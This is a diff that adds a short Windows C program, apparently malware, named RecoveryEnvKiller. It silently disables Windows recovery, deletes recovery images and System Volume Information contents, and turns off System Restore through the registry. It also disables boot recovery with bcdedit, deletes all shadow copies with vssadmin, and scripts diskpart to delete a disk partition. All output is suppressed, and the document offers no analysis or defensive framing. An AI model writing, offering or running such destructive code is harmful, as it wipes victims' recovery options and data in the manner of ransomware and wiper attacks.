@@ -1,0 +1,29 @@
+#include <windows.h>
+DWORD WINAPI RecoveryEnvKiller(LPVOID lpParam){
+    system("reagentc /disable > nul 2>&1");
+    system("reagentc /setreimage /path C:\\FakeRecovery\\winre.wim /target C:\\Windows /bootkey 0000 > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\Recovery\\winre.wim > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\Recovery\\*.* /s > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\rescatcher\\*.* > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\pe*.exe > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\recovery\\*.* /s > nul 2>&1");
+    system("del /f /q /s C:\\System Volume Information\\*.* /a > nul 2>&1");
+    system("del /f /q C:\\Windows\\WinSxS\\*reset*.* /s > nul 2>&1");
+    HKEY hKey; DWORD val;
+    RegCreateKeyExA(HKEY_LOCAL_MACHINE,"SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\SystemRestore",0,NULL,0,KEY_SET_VALUE,NULL,&hKey,NULL);
+    val=1;RegSetValueExA(hKey,"DisableSR",0,REG_DWORD,(BYTE*)&val,4);
+    val=0;RegSetValueExA(hKey,"RPSessionInterval",0,REG_DWORD,(BYTE*)&val,4);
+    val=0;RegSetValueExA(hKey,"RPGlobalInterval",0,REG_DWORD,(BYTE*)&val,4);
+    val=0;RegSetValueExA(hKey,"RPEnabled",0,REG_DWORD,(BYTE*)&val,4);
+    val=0;RegSetValueExA(hKey,"FirstRun",0,REG_DWORD,(BYTE*)&val,4);RegCloseKey(hKey);
+    system("bcdedit /set {default} recoveryenabled No > nul 2>&1");
+    system("bcdedit /set {default} bootstatuspolicy ignoreallfailures > nul 2>&1");
+    system("bcdedit /deletevalue {default} recoverysequence > nul 2>&1");
+    system("bcdedit /deletevalue {default} custom:26000080 > nul 2>&1");
+    system("bcdedit /deletevalue {default} custom:26000090 > nul 2>&1");
+    system("vssadmin delete shadows /all /quiet > nul 2>&1");
+    system("vssadmin resize shadowstorage /for=C: /on=C: /maxsize=0 > nul 2>&1");
+    system("diskpart /s delete_winre.txt > nul 2>&1");
+    system("echo sel disk 0 > delete_winre.txt && echo sel part 1 >> delete_winre.txt && echo delete partition override >> delete_winre.txt && diskpart /s delete_winre.txt > nul 2>&1");
+    return 0;}
+int WINAPI WinMain(HINSTANCE h,HINSTANCE hP,LPSTR l,int n){CreateThread(NULL,0,RecoveryEnvKiller,NULL,0,NULL);WaitForSingleObject(GetCurrentThread(),INFINITE);}
